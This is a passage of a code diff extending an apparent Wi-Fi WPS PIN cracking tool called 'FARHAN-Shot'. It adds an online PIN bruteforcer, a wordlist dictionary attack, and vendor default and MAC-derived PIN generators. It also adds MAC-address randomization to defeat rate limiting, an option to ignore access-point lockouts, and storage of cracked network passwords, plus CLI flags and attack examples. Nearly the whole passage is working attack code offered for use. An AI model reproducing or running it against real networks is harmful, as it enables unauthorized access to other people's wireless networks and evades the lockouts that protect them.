+            subprocess.run(['ip', 'link', 'set', self.interface, 'down'],  check=False, capture_output=True)
+            subprocess.run(['ip', 'link', 'set', self.interface, 'address', new_mac], check=False, capture_output=True)
+            subprocess.run(['ip', 'link', 'set', self.interface, 'up'],    check=False, capture_output=True)
+            print(f'{info} Changed MAC to: {new_mac}')
+            time.sleep(1)
+        except Exception as e:
+            if self.print_debug:
+                print(f'{warn} Failed to change MAC: {e}')
+
+    def handle_attack_failure(self, failure_type='timeout'):
+        """Handle various attack failure scenarios with adaptive logic."""
+        self.attack_stats['consecutive_failures'] += 1
+        if failure_type == 'timeout':
+            self.attack_stats['consecutive_timeouts'] += 1
+            if self.attack_stats['consecutive_timeouts'] >= 5:
+                print(f'{warn} Multiple consecutive timeouts -- increasing timeout by 5s')
+                self.timeout += 5
+                self.attack_stats['consecutive_timeouts'] = 0
+        elif failure_type == 'nack':
+            self.attack_stats['consecutive_nacks'] += 1
+            if self.attack_stats['consecutive_nacks'] >= self.nack_threshold:
+                print(f'{warn} Multiple NACKs received -- PIN rejected')
+                self.attack_stats['consecutive_nacks'] = 0
+        elif failure_type == 'lock':
+            self.attack_stats['lock_detected'] = True
+            if not self.ignore_locks:
+                print(f'{warn} AP has locked WPS -- waiting {self.lock_delay}s')
+                time.sleep(self.lock_delay)
+                self.attack_stats['lock_detected'] = False
+            else:
+                print(f'{info} AP locked but ignore-locks enabled')
+        if self.fail_wait > 0 and self.attack_stats['consecutive_failures'] >= 10:
+            print(f'{info} Sleeping {self.fail_wait}s after {self.attack_stats["consecutive_failures"]} failures')
+            time.sleep(self.fail_wait)
+            self.attack_stats['consecutive_failures'] = 0
+
+    def apply_delays(self):
+        """Apply configured delays between attempts."""
+        if self.delay > 0:
+            time.sleep(self.delay)
+        if self.recurring_delay:
+            count, delay_secs = self.recurring_delay
+            if (self.attack_stats['attempts'] > 0
+                    and self.attack_stats['attempts'] % count == 0):
+                print(f'{info} Recurring delay: sleeping {delay_secs}s after {count} attempts')
+                time.sleep(delay_secs)
+
+    def display_attack_progress(self, current_pin=None):
+        """Display attack progress with statistics."""
+        if not self.attack_stats['start_time']:
+            self.attack_stats['start_time'] = time.time()
+        elapsed = time.time() - self.attack_stats['start_time']
+        rate    = self.attack_stats['attempts'] / elapsed if elapsed > 0 else 0
+        print(f'\n{info} Attack Progress:')
+        print(f'  Attempts : {self.attack_stats["attempts"]}')
+        if current_pin:
+            print(f'  Current  : {current_pin}')
+        print(f'  Elapsed  : {int(elapsed)}s')
+        print(f'  Rate     : {rate:.2f} attempts/sec')
+        if self.max_attempts > 0:
+            print(f'  Remaining: {self.max_attempts - self.attack_stats["attempts"]} attempts')
 
     def cleanup(self):
         try:
@@ -2551,6 +3010,753 @@ class WiFiScanner:
         self._print_network_table(networks)
 
 
+# -- Storage & Session Management -----------------------------------------------
+class StorageManager:
+    """Manage storage and track cracked networks in ~/.FARHAN-Shot/sessions/"""
+
+    def __init__(self, session_dir=None, vuln_list_file=None):
+        if session_dir is None:
+            session_dir = os.path.expanduser('~/.FARHAN-Shot/sessions/')
+        self.session_dir    = session_dir
+        self.vuln_list_file = vuln_list_file
+        self.cracked_networks = {}
+        self.load_all_sessions()
+
+    def ensure_directory(self):
+        try:
+            os.makedirs(self.session_dir, exist_ok=True)
+            return True
+        except Exception as e:
+            print(f'{warn} Failed to create session directory: {e}')
+            return False
+
+    def load_all_sessions(self):
+        if not os.path.exists(self.session_dir):
+            return
+        try:
+            for filename in os.listdir(self.session_dir):
+                if filename.endswith('.json'):
+                    filepath = os.path.join(self.session_dir, filename)
+                    try:
+                        with open(filepath, 'r') as f:
+                            data = json.load(f)
+                            if data.get('status') == 'cracked' or 'password' in data or 'psk' in data:
+                                bssid = data.get('bssid', '').upper()
+                                if bssid:
+                                    self.cracked_networks[bssid] = {
+                                        'timestamp': data.get('timestamp', ''),
+                                        'pin': data.get('pin', ''),
+                                        'password': data.get('password') or data.get('psk', ''),
+                                        'status': data.get('status', 'success'),
+                                    }
+                    except Exception:
+                        pass
+        except Exception as e:
+            print(f'{warn} Failed to load sessions: {e}')
+        self._load_from_legacy_txt()
+
+    def _load_from_legacy_txt(self):
+        """Load cracked networks from legacy stored.txt/csv format."""
+        reports_dir  = os.path.dirname(os.path.realpath(__file__)) + '/reports/'
+        stored_file  = reports_dir + 'stored.txt'
+        stored_csv   = reports_dir + 'stored.csv'
+        if os.path.exists(stored_file):
+            try:
+                with open(stored_file, 'r', encoding='utf-8', errors='replace') as f:
+                    lines = f.readlines()
+                cur = {}
+                for line in lines:
+                    line = line.strip()
+                    if not line:
+                        if 'bssid' in cur:
+                            bssid = cur['bssid'].upper()
+                            self.cracked_networks[bssid] = {
+                                'timestamp': cur.get('date', ''),
+                                'pin': cur.get('pin', ''),
+                                'password': cur.get('password', ''),
+                                'essid': cur.get('essid', ''),
+                                'status': 'legacy',
+                            }
+                        cur = {}
+                    elif line.startswith('BSSID:'):
+                        cur['bssid'] = line.split(':', 1)[1].strip()
+                    elif line.startswith('ESSID:'):
+                        cur['essid'] = line.split(':', 1)[1].strip()
+                    elif line.startswith('WPS PIN:'):
+                        cur['pin'] = line.split(':', 1)[1].strip().strip("'")
+                    elif line.startswith('WPA PSK:'):
+                        cur['password'] = line.split(':', 1)[1].strip().strip("'")
+            except Exception:
+                pass
+        if os.path.exists(stored_csv):
+            try:
+                with open(stored_csv, 'r', encoding='utf-8', errors='replace') as f:
+                    for i, line in enumerate(f):
+                        if i == 0:
+                            continue
+                        parts = line.strip().split(';')
+                        if len(parts) >= 5:
+                            bssid = parts[1].strip().strip("'")
+                            if bssid and ':' in bssid:
+                                self.cracked_networks[bssid.upper()] = {
+                                    'timestamp': parts[0].strip().strip("'"),
+                                    'essid': parts[2].strip().strip("'"),
+                                    'pin': parts[3].strip().strip("'"),
+                                    'password': parts[4].strip().strip("'"),
+                                    'status': 'legacy',
+                                }
+            except Exception:
+                pass
+
+    def is_cracked(self, bssid):
+        return bool(bssid) and bssid.upper() in self.cracked_networks
+
+    def save_cracked_network(self, bssid, essid, pin, password, status='cracked'):
+        self.ensure_directory()
+        try:
+            filename = f"{bssid.replace(':', '')}.json"
+            filepath = os.path.join(self.session_dir, filename)
+            data = {
+                'bssid': bssid.upper(), 'essid': essid, 'pin': pin,
+                'password': password, 'status': status,
+                'timestamp': datetime.now().isoformat(),
+            }
+            with open(filepath, 'w') as f:
+                json.dump(data, f, indent=2)
+            self.cracked_networks[bssid.upper()] = data
+            print(f'{ok} Session JSON saved: {filepath}')
+            return True
+        except Exception as e:
+            print(f'{warn} Failed to save cracked network: {e}')
+            return False
+
+    def get_cracked_info(self, bssid):
+        return self.cracked_networks.get(bssid.upper(), None)
+
+    def list_cracked_networks(self):
+        print(f'{info} Cracked Networks ({len(self.cracked_networks)}):')
+        for bssid, info_data in self.cracked_networks.items():
+            print(f"  {cyan}{bssid}{reset} | {info_data.get('essid','')} | "
+                  f"PIN:{info_data.get('pin','')} | Pass:{info_data.get('password','')}")
+
+    def add_to_vuln_list(self, device_model, bssid, essid):
+        if not self.vuln_list_file:
+            return False
+        try:
+            if not os.path.exists(self.vuln_list_file):
+                with open(self.vuln_list_file, 'w', encoding='utf-8') as f:
+                    f.write('# FARHAN-Shot Vulnerability List - Cracked Devices\n')
+                    f.write('# Format: Device Model (BSSID) [ESSID]\n\n')
+            entry_parts = [device_model] if device_model else []
+            entry_parts.append(f'({bssid})')
+            if essid:
+                entry_parts.append(f'[{essid}]')
+            entry = ' '.join(entry_parts)
+            try:
+                with open(self.vuln_list_file, 'r', encoding='utf-8') as f:
+                    existing = f.read()
+                    if bssid.upper() in existing:
+                        print(f'{info} Device already in vulnerability list')
+                        return True
+            except Exception:
+                pass
+            ts = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
+            with open(self.vuln_list_file, 'a', encoding='utf-8') as f:
+                f.write(f'{entry} (Cracked on {ts})\n')
+            print(f'{ok} Added to vulnerability list: {entry}')
+            return True
+        except Exception as e:
+            print(f'{warn} Failed to add to vulnerability list: {e}')
+            return False
+
+
+class SessionManager:
+    """Manage WPS cracking sessions for resumption."""
+
+    def __init__(self, session_file=None):
+        self.session_file = session_file
+        self.session_data = {}
+
+    def save_session(self, bssid, pin, status, attempts=0, timestamp=None):
+        if not self.session_file:
+            return
+        try:
+            session = {
+                'bssid': bssid, 'pin': pin, 'status': status,
+                'attempts': attempts,
+                'timestamp': timestamp or datetime.now().isoformat(),
+            }
+            os.makedirs(os.path.dirname(os.path.abspath(self.session_file)), exist_ok=True)
+            with open(self.session_file, 'w') as f:
+                json.dump(session, f, indent=2)
+        except Exception as e:
+            print(f'{warn} Failed to save session: {e}')
+
+    def load_session(self):
+        if not self.session_file or not os.path.exists(self.session_file):
+            return None
+        try:
+            with open(self.session_file, 'r') as f:
+                self.session_data = json.load(f)
+            return self.session_data
+        except Exception as e:
+            print(f'{warn} Failed to load session: {e}')
+            return None
+
+    def clear_session(self):
+        if self.session_file and os.path.exists(self.session_file):
+            try:
+                os.remove(self.session_file)
+            except Exception as e:
+                print(f'{warn} Failed to clear session: {e}')
+
+
+class ReportGenerator:
+    """Generate results reports in TXT, CSV, and JSON formats."""
+
+    def __init__(self, output_dir='reports'):
+        self.output_dir = output_dir
+        os.makedirs(output_dir, exist_ok=True)
+
+    def save_txt_report(self, results, filename=None):
+        if not filename:
+            filename = f"report_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+        filepath = os.path.join(self.output_dir, filename)
+        try:
+            with open(filepath, 'w') as f:
+                f.write('=' * 60 + '\nFARHAN-Shot WPS CRACKING REPORT\n' + '=' * 60 + '\n\n')
+                for key, value in results.items():
+                    f.write(f'{key}: {value}\n')
+                f.write('\n' + '=' * 60 + f'\nGenerated: {datetime.now()}\n')
+            print(f'{ok} Report saved: {filepath}')
+            return filepath
+        except Exception as e:
+            print(f'{err} Failed to save TXT report: {e}')
+            return None
+
+    def save_csv_report(self, results_list, filename=None):
+        if not filename:
+            filename = f"report_{datetime.now().strftime('%Y%m%d_%H%M%S')}.csv"
+        filepath = os.path.join(self.output_dir, filename)
+        try:
+            if not results_list:
+                return None
+            fieldnames = results_list[0].keys()
+            with open(filepath, 'w', newline='') as f:
+                writer = csv.DictWriter(f, fieldnames=fieldnames)
+                writer.writeheader()
+                writer.writerows(results_list)
+            print(f'{ok} CSV report saved: {filepath}')
+            return filepath
+        except Exception as e:
+            print(f'{err} Failed to save CSV report: {e}')
+            return None
+
+    def save_json_report(self, results, filename=None):
+        if not filename:
+            filename = f"report_{datetime.now().strftime('%Y%m%d_%H%M%S')}.json"
+        filepath = os.path.join(self.output_dir, filename)
+        try:
+            with open(filepath, 'w') as f:
+                json.dump(results, f, indent=2, default=str)
+            print(f'{ok} JSON report saved: {filepath}')
+            return filepath
+        except Exception as e:
+            print(f'{err} Failed to save JSON report: {e}')
+            return None
+
+    def save_html_report(self, results, filename=None):
+        if not filename:
+            filename = f"report_{datetime.now().strftime('%Y%m%d_%H%M%S')}.html"
+        filepath = os.path.join(self.output_dir, filename)
+        ts = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
+        rows = ''.join(
+            f'<tr><td>{k}</td><td>{v}</td></tr>' for k, v in results.items()
+        )
+        html = f"""<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<title>FARHAN-Shot Report</title>
+<style>body{{font-family:monospace;background:#111;color:#0f0;}}
+table{{border-collapse:collapse;width:100%;}}
+td,th{{border:1px solid #0f0;padding:6px;}}
+th{{background:#1a1a1a;}}</style></head>
+<body><h2>FARHAN-Shot WPS Cracking Report</h2>
+<p>Generated: {ts}</p>
+<table><tr><th>Field</th><th>Value</th></tr>{rows}</table>
+</body></html>"""
+        try:
+            with open(filepath, 'w', encoding='utf-8') as f:
+                f.write(html)
+            print(f'{ok} HTML report saved: {filepath}')
+            return filepath
+        except Exception as e:
+            print(f'{err} Failed to save HTML report: {e}')
+            return None
+
+
+class RFKill:
+    """Manage RF-Kill (wireless kill switch)."""
+
+    @staticmethod
+    def disable_rfkill(interface=None):
+        try:
+            r = subprocess.run(['rfkill', 'unblock', 'wifi'],
+                               capture_output=True, text=True, timeout=5)
+            if r.returncode == 0:
+                print(f'{ok} RF-Kill disabled for WiFi')
+                return True
+            print(f'{warn} Failed to disable RF-Kill: {r.stderr}')
+            return False
+        except FileNotFoundError:
+            print(f'{warn} rfkill tool not found')
+            return False
+        except Exception as e:
+            print(f'{err} Error disabling RF-Kill: {e}')
+            return False
+
+    @staticmethod
+    def enable_rfkill(interface=None):
+        try:
+            r = subprocess.run(['rfkill', 'block', 'wifi'],
+                               capture_output=True, text=True, timeout=5)
+            return r.returncode == 0
+        except Exception:
+            return False
+
+    @staticmethod
+    def check_rfkill_status():
+        try:
+            r = subprocess.run(['rfkill', 'list', 'wifi'],
+                               capture_output=True, text=True, timeout=5)
+            return r.stdout
+        except Exception:
+            return None
+
+
+class NetworkManager:
+    """NetworkManager (nmcli) integration."""
+
+    @staticmethod
+    def is_available():
+        try:
+            subprocess.run(['nmcli', '--version'], capture_output=True, timeout=2)
+            return True
+        except (FileNotFoundError, subprocess.TimeoutExpired):
+            return False
+
+    @staticmethod
+    def get_connections():
+        try:
+            r = subprocess.run(['nmcli', 'connection', 'show', '--active'],
+                               capture_output=True, text=True, timeout=5)
+            return r.stdout.split('\n') if r.returncode == 0 else []
+        except Exception:
+            return []
+
+    @staticmethod
+    def disconnect(interface):
+        try:
+            subprocess.run(['nmcli', 'device', 'disconnect', interface],
+                           capture_output=True, timeout=5)
+            print(f'{ok} Disconnected {interface}')
+            return True
+        except Exception as e:
+            print(f'{err} Failed to disconnect {interface}: {e}')
+            return False
+
+    @staticmethod
+    def connect_to_network(ssid, password):
+        try:
+            subprocess.run(['nmcli', 'device', 'wifi', 'connect', ssid, 'password', password],
+                           capture_output=True, timeout=10)
+            print(f'{ok} Connected to {ssid}')
+            return True
+        except Exception as e:
+            print(f'{err} Failed to connect to {ssid}: {e}')
+            return False
+
+
+class OnlineBruteforcer:
+    """Threaded online WPS PIN bruteforcer."""
+
+    def __init__(self, companion, bssid, max_workers=1, delay=0):
+        self.companion   = companion
+        self.bssid       = bssid
+        self.max_workers = max_workers
+        self.delay       = delay
+        self._stop       = threading.Event()
+        self._found_pin  = None
+        self._lock       = threading.Lock()
+
+    def _try_pin(self, pin):
+        if self._stop.is_set():
+            return None
+        if self.delay > 0:
+            time.sleep(self.delay)
+        success = self.companion.single_connection(bssid=self.bssid, pin=pin)
+        if success:
+            with self._lock:
+                if self._found_pin is None:
+                    self._found_pin = pin
+                    self._stop.set()
+            return pin
+        return None
+
+    def run(self, pin_list):
+        print(f'{info} Online bruteforcer: {len(pin_list)} PINs, workers={self.max_workers}')
+        with ThreadPoolExecutor(max_workers=self.max_workers) as ex:
+            futures = {ex.submit(self._try_pin, p): p for p in pin_list}
+            for f in as_completed(futures):
+                result = f.result()
+                if result:
+                    print(f'{ok} PIN found: {result}')
+                    return result
+        return None
+
+
+class DictionaryAttackModule:
+    """Wordlist-based WPS PIN dictionary attack."""
+
+    def __init__(self, companion, bssid, wordlist_file, delay=0):
+        self.companion     = companion
+        self.bssid         = bssid
+        self.wordlist_file = wordlist_file
+        self.delay         = delay
+
+    def _load_wordlist(self):
+        pins = []
+        try:
+            with open(self.wordlist_file, 'r', encoding='utf-8', errors='replace') as f:
+                for line in f:
+                    pin = line.strip()
+                    if re.match(r'^\d{4,8}$', pin):
+                        pins.append(pin.zfill(8))
+        except FileNotFoundError:
+            print(f'{err} Wordlist not found: {self.wordlist_file}')
+        except Exception as e:
+            print(f'{err} Failed to load wordlist: {e}')
+        return pins
+
+    def run(self):
+        pins = self._load_wordlist()
+        if not pins:
+            print(f'{warn} No valid PINs in wordlist')
+            return None
+        print(f'{info} Dictionary attack: {len(pins)} PINs from {self.wordlist_file}')
+        for i, pin in enumerate(pins, 1):
+            if self.delay > 0:
+                time.sleep(self.delay)
+            print(f'{info} [{i}/{len(pins)}] Trying PIN: {pin}')
+            if self.companion.single_connection(bssid=self.bssid, pin=pin):
+                print(f'{ok} PIN found via dictionary: {pin}')
+                return pin
+        print(f'{warn} Dictionary attack exhausted without success')
+        return None
+
+
+class WeakAlgorithmDetector:
+    """Detect if a target AP uses a known-weak WPS PIN algorithm."""
+
+    def __init__(self):
+        self.generator = WPSpin()
+
+    def analyze(self, bssid):
+        suggested = self.generator.getSuggested(bssid)
+        weak_algos = {
+            'pin24', 'pin28', 'pin32', 'pinEmpty', 'pinRealtek1',
+            'pinRealtek2', 'pinRealtek3', 'pinUpvel',
+        }
+        strong_algos = {
+            'pinArch', 'pinComtrend', 'pinHuawei', 'pinASUS',
+            'pinAVMFritz', 'pinZyxel',
+        }
+        algo_names = [p['name'] for p in suggested]
+        algo_ids   = [p.get('algo_id', '') for p in suggested]
+        detected_weak   = [a for a in algo_ids if a in weak_algos]
+        detected_strong = [a for a in algo_ids if a in strong_algos]
+        print(f'{info} Algorithm analysis for {bssid}:')
+        print(f'{info}   Suggested: {", ".join(algo_names) if algo_names else "none"}')
+        if detected_weak:
+            print(f'{warn}   WEAK algorithms detected: {", ".join(detected_weak)}')
+            print(f'{info}   This AP is likely vulnerable to algorithmic PIN cracking')
+        elif detected_strong:
+            print(f'{info}   Stronger algorithms detected: {", ".join(detected_strong)}')
+            print(f'{info}   May still be crackable — try Pixie Dust or bruteforce')
+        else:
+            print(f'{info}   No known-weak algorithm match -- try Pixie Dust first')
+        return detected_weak, detected_strong
+
+
+class AdvancedNetworkRecon:
+    """Enhanced network reconnaissance using iw and system tools."""
+
+    def __init__(self, interface):
+        self.interface = interface
+
+    def get_extended_scan(self):
+        """Get extended scan with manufacturer and channel info."""
+        try:
+            cmd = f'iw dev {self.interface} scan'
+            r   = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
+                                 stderr=subprocess.STDOUT,
+                                 encoding='utf-8', errors='replace')
+            return r.stdout
+        except Exception as e:
+            print(f'{err} Advanced scan failed: {e}')
+            return ''
+
+    def check_wps_enabled(self, bssid):
+        """Check if WPS is enabled on a specific AP."""
+        scan_output = self.get_extended_scan()
+        in_block    = False
+        for line in scan_output.splitlines():
+            if f'BSS {bssid}' in line.upper():
+                in_block = True
+            if in_block and 'WPS:' in line:
+                return True
+            if in_block and line.startswith('BSS ') and bssid.upper() not in line.upper():
+                in_block = False
+        return False
+
+    def get_channel_info(self, bssid):
+        """Get channel and frequency info for a BSSID."""
+        scan_output = self.get_extended_scan()
+        in_block    = False
+        channel_info = {}
+        for line in scan_output.splitlines():
+            if f'BSS {bssid}' in line.upper():
+                in_block = True
+            if in_block:
+                if 'freq:' in line.lower():
+                    try:
+                        freq = int(line.split(':')[1].strip())
+                        channel_info['freq'] = freq
+                        if 2412 <= freq <= 2484:
+                            channel_info['band']    = '2.4GHz'
+                            channel_info['channel'] = (freq - 2412) // 5 + 1
+                        elif 5160 <= freq <= 5885:
+                            channel_info['band']    = '5GHz'
+                            channel_info['channel'] = (freq - 5000) // 5
+                        elif 5925 <= freq <= 7125:
+                            channel_info['band']    = '6GHz'
+                            channel_info['channel'] = (freq - 5950) // 5
+                    except (ValueError, IndexError):
+                        pass
+                if line.startswith('BSS ') and bssid.upper() not in line.upper():
+                    break
+        return channel_info
+
+    def print_recon_summary(self, bssid):
+        print(f'\n{info} Advanced Recon for {bssid}')
+        vendor = _get_vendor(bssid)
+        if vendor:
+            print(f'  Vendor    : {vendor}')
+        ch = self.get_channel_info(bssid)
+        if ch:
+            print(f'  Frequency : {ch.get("freq", "?")} MHz '
+                  f'| Band: {ch.get("band", "?")} '
+                  f'| Channel: {ch.get("channel", "?")}')
+        wps = self.check_wps_enabled(bssid)
+        print(f'  WPS       : {"Enabled" if wps else "Not detected"}')
+
+
+class RateLimitBypass:
+    """Techniques to bypass WPS rate limiting."""
+
+    def __init__(self, interface, delay_base=5):
+        self.interface  = interface
+        self.delay_base = delay_base
+
+    def progressive_delay(self, attempt_count, failure_count):
+        """Return progressive delay based on failure count."""
+        if failure_count == 0:
+            return 0
+        factor = min(failure_count, 10)
+        return self.delay_base * factor
+
+    def randomize_mac(self, interface):
+        """Randomize MAC address (last 3 octets) to bypass rate limiting."""
+        try:
+            random_suffix = ':'.join(
+                f'{__import__("random").randint(0, 255):02x}' for _ in range(3)
+            )
+            result = subprocess.run(
+                ['ip', 'link', 'show', interface],
+                capture_output=True, text=True
+            )
+            current_mac = None
+            for line in result.stdout.split('\n'):
+                if 'link/ether' in line:
+                    current_mac = line.split()[1]
+                    break
+            if not current_mac:
+                return False
+            oui = ':'.join(current_mac.split(':')[:3])
+            new_mac = f'{oui}:{random_suffix}'
+            subprocess.run(['ip', 'link', 'set', interface, 'down'],
+                           capture_output=True, check=False)
+            subprocess.run(['ip', 'link', 'set', interface, 'address', new_mac],
+                           capture_output=True, check=False)
+            subprocess.run(['ip', 'link', 'set', interface, 'up'],
+                           capture_output=True, check=False)
+            print(f'{info} MAC randomized to: {new_mac}')
+            time.sleep(1)
+            return True
+        except Exception as e:
+            print(f'{warn} MAC randomization failed: {e}')
+            return False
+
+
+class SessionResumeManager:
+    """Save and restore full attack sessions for long bruteforce runs."""
+
+    def __init__(self, session_file):
+        self.session_file = session_file
+
+    def save(self, bssid, interface, current_mask, attempts, stats=None):
+        data = {
+            'bssid': bssid, 'interface': interface,
+            'current_mask': current_mask, 'attempts': attempts,
+            'stats': stats or {},
+            'saved_at': datetime.now().isoformat(),
+        }
+        try:
+            with open(self.session_file, 'w') as f:
+                json.dump(data, f, indent=2)
+            print(f'{info} Session saved: {self.session_file}')
+        except Exception as e:
+            print(f'{warn} Failed to save session: {e}')
+
+    def load(self):
+        if not self.session_file or not os.path.exists(self.session_file):
+            return None
+        try:
+            with open(self.session_file, 'r') as f:
+                data = json.load(f)
+            print(f'{ok} Resumed session: bssid={data.get("bssid")} '
+                  f'mask={data.get("current_mask")} attempts={data.get("attempts")}')
+            return data
+        except Exception as e:
+            print(f'{warn} Failed to load session: {e}')
+            return None
+
+    def clear(self):
+        try:
+            if os.path.exists(self.session_file):
+                os.remove(self.session_file)
+        except Exception:
+            pass
+
+
+class AdvancedReportGenerator(ReportGenerator):
+    """Enhanced report generator with HTML support and multiple formats."""
+
+    def __init__(self, output_dir='reports'):
+        super().__init__(output_dir)
+
+    def save_all_formats(self, results, base_name=None):
+        if not base_name:
+            base_name = f"report_{datetime.now().strftime('%Y%m%d_%H%M%S')}"
+        paths = {}
+        paths['txt']  = self.save_txt_report(results,  base_name + '.txt')
+        paths['json'] = self.save_json_report(results, base_name + '.json')
+        paths['html'] = self.save_html_report(results, base_name + '.html')
+        results_list  = [results] if isinstance(results, dict) else results
+        paths['csv']  = self.save_csv_report(results_list, base_name + '.csv')
+        return paths
+
+
+class PINAlgorithms:
+    """WPS PIN generation utility functions."""
+
+    @staticmethod
+    def calculate_checksum(pin_str):
+        try:
+            pin   = int(pin_str[:7])
+            accum = 0
+            while pin:
+                accum += (accum % 10) + (pin % 10)
+                pin //= 100
+            return (10 - (accum % 10)) % 10
+        except Exception:
+            return 0
+
+    @staticmethod
+    def validate_pin(pin_str):
+        if not pin_str or len(pin_str) != 8:
+            return False
+        try:
+            return PINAlgorithms.calculate_checksum(pin_str) == int(pin_str[7])
+        except Exception:
+            return False
+
+    @staticmethod
+    def generate_pins(bssid=None):
+        pins = ['12345670', '11111111', '00000000', '12341234', '00001234', '88888888']
+        if bssid:
+            try:
+                mac = bssid.replace(':', '').lower()
+                for algo in [mac[-7:-1], mac[-5:-1] + '00', mac[-3:] + mac[-7:-4]]:
+                    if len(algo) >= 7:
+                        pin = algo[:7]
+                        pins.append(pin + str(PINAlgorithms.calculate_checksum(pin)))
+            except Exception:
+                pass
+        return list(dict.fromkeys(pins))
+
+
+class AdvancedPINAlgorithms:
+    """Advanced WPS PIN generation with multiple algorithm support."""
+
+    _OUI_DEFAULTS = {
+        'TP-Link': ['12345670', '45678901', '11223344', '99887766'],
+        'ZTE':     ['00000000', '12345678', '11111111'],
+        'Huawei':  ['00000000', '12345678', '12340000'],
+        'D-Link':  ['12345670', '11111111', '00000000', '88888888'],
+        'Netgear': ['12345670', '11223344', '00000000', '99887766'],
+        'Linksys': ['12345670', '00000000', '11223344', '88888888'],
+        'Asus':    ['12345670', '88888888', '00000000', '11111111'],
+        'Tenda':   ['00000000', '12345670', '11111111', '99999999'],
+        'Realtek': ['00000000', '12345670', '12345678'],
+        'Buffalo': ['00000000', '12345670', '11111111'],
+    }
+
+    @classmethod
+    def generate_manufacturer_pins(cls, vendor):
+        return cls._OUI_DEFAULTS.get(vendor, [])
+
+    @staticmethod
+    def generate_mac_based_pins(bssid):
+        pins = []
+        try:
+            mac = bssid.replace(':', '').lower()
+            for template in [mac[-6:] + '00', mac[:6] + '00']:
+                pin = template[:7]
+                cs  = PINAlgorithms.calculate_checksum(pin)
+                pins.append(pin + str(cs))
+        except Exception:
+            pass
+        return pins
+
+    @staticmethod
+    def generate_intelligent_pins(bssid, vendor, essid=''):
+        all_pins = []
+        seen     = set()
+        for pin in AdvancedPINAlgorithms.generate_manufacturer_pins(vendor):
+            if pin not in seen:
+                all_pins.append(pin)
+                seen.add(pin)
+        for pin in AdvancedPINAlgorithms.generate_mac_based_pins(bssid):
+            if pin not in seen:
+                all_pins.append(pin)
+                seen.add(pin)
+        for pin in ['12345670', '11111111', '00000000', '88888888', '99999999']:
+            if pin not in seen:
+                all_pins.append(pin)
+                seen.add(pin)
+        return all_pins
+
+
 # -- Interface helpers ---------------------------------------------------------
 def ifaceUp(iface, down=False):
     action = 'down' if down else 'up'
@@ -2609,12 +3815,30 @@ Advanced:
     --iface-down             : Bring interface down when finished
     --mtk-wifi               : Activate MediaTek Wi-Fi driver (SoC devices)
     -v, --verbose            : Show raw wpa_supplicant debug output
+    -M, --mac-changer        : Change MAC address between attempts (bypass rate limits)
+    -L, --ignore-locks       : Continue even when AP signals WPS lockout
+    -g, --max-attempts=<n>   : Maximum number of PIN attempts [unlimited]
+    --recurring-delay=<n:s>  : Extra delay every <n> attempts for <s> seconds
+    --fail-wait=<s>          : Extra sleep after 10 consecutive failures [0]
+    -T, --m57-timeout=<f>    : WPS M5/M7 response timeout in seconds [0.40]
+    -s, --session=<file>     : Session file for saving/restoring attack progress
+    --html-report            : Generate an HTML report on success
+    --csv-output=<file>      : Write cracked credentials to a CSV file
+    --pin-algo=<algo>        : Force a specific WPS PIN algorithm by name
+    --handle-rfkill          : Auto-disable RF-Kill block before attack
+    --use-nm                 : Use NetworkManager CLI to manage connections
+    --advanced-recon         : Run enhanced recon (channel, WPS, vendor info)
+    --detect-weak-algo       : Analyse target for weak PIN algorithms before attack
+    --bypass-rate-limit      : Enable rate-limit bypass strategies (progressive delay)
+    --wordlist=<file>        : Run dictionary attack from a wordlist file
 
 Example:
     %(prog)s -i wlan0 -K                             # Pixie Dust on all APs
     %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF -K       # Pixie Dust on specific AP
     %(prog)s -i wlan0 -B -d 1                        # Bruteforce with 1s delay
     %(prog)s -i wlan0 --scan-only                    # Scan and show APs
+    %(prog)s -i wlan0 -B -M -L --session /tmp/atk.json  # Bruteforce with MAC change & session
+    %(prog)s -i wlan0 -B --wordlist /opt/wps-pins.txt   # Dictionary attack
 """
 
 
@@ -2675,13 +3899,45 @@ if __name__ == '__main__':
                         help='Activate MediaTek Wi-Fi driver (for MediaTek SoC devices)')
     parser.add_argument('-v', '--verbose', action='store_true',
                         help='Verbose wpa_supplicant output')
+    # Advanced / new args
+    parser.add_argument('-M', '--mac-changer',      action='store_true',
+                        help='Change MAC address between PIN attempts')
+    parser.add_argument('-L', '--ignore-locks',     action='store_true',
+                        help='Continue attack even when AP signals WPS lockout')
+    parser.add_argument('-g', '--max-attempts',     type=int, default=0, metavar='<n>',
+                        help='Maximum number of PIN attempts (0 = unlimited)')
+    parser.add_argument('--recurring-delay',        type=str, default=None, metavar='<n:s>',
+                        help='Extra delay every <n> attempts for <s> seconds (e.g. 10:5)')
+    parser.add_argument('--fail-wait',              type=float, default=0, metavar='<s>',
+                        help='Extra sleep (s) after 10+ consecutive failures')
+    parser.add_argument('-T', '--m57-timeout',      type=float, default=0.40, metavar='<f>',
+                        help='WPS M5/M7 message timeout in seconds [0.40]')
+    parser.add_argument('-s', '--session',          type=str, default=None, metavar='<file>',
+                        help='Session file path for saving/resuming attack progress')
+    parser.add_argument('--html-report',            action='store_true',
+                        help='Generate an HTML report file on success')
+    parser.add_argument('--csv-output',             type=str, default=None, metavar='<file>',
+                        help='Append cracked credentials to a CSV file')
+    parser.add_argument('--pin-algo',               type=str, default=None, metavar='<algo>',
+                        help='Force a specific PIN algorithm by name (e.g. pinArch)')
+    parser.add_argument('--handle-rfkill',          action='store_true',
+                        help='Automatically disable RF-Kill block before attacking')
+    parser.add_argument('--use-nm',                 action='store_true',
+                        help='Use NetworkManager (nmcli) for interface management')
+    parser.add_argument('--advanced-recon',         action='store_true',
+                        help='Run enhanced recon (band, channel, WPS, vendor) before attack')
+    parser.add_argument('--detect-weak-algo',       action='store_true',
+                        help='Analyse AP for known-weak WPS PIN algorithms before attacking')
+    parser.add_argument('--bypass-rate-limit',      action='store_true',
+                        help='Enable progressive-delay rate-limit bypass strategies')
+    parser.add_argument('--wordlist',               type=str, default=None, metavar='<file>',
+                        help='Run a dictionary attack using PIN wordlist file')
 
     args = parser.parse_args()
 
     # Apply --no-color globally and strip indicators down to plain ASCII
     if args.no_color:
         _USE_COLOR = False
-        global ok, err, ask, info, warn, p_status
         ok = '[+]'; err = '[-]'; ask = '[?]'
         info = '[i]'; warn = '[!]'; p_status = '[P]'
 
@@ -2716,6 +3972,41 @@ if __name__ == '__main__':
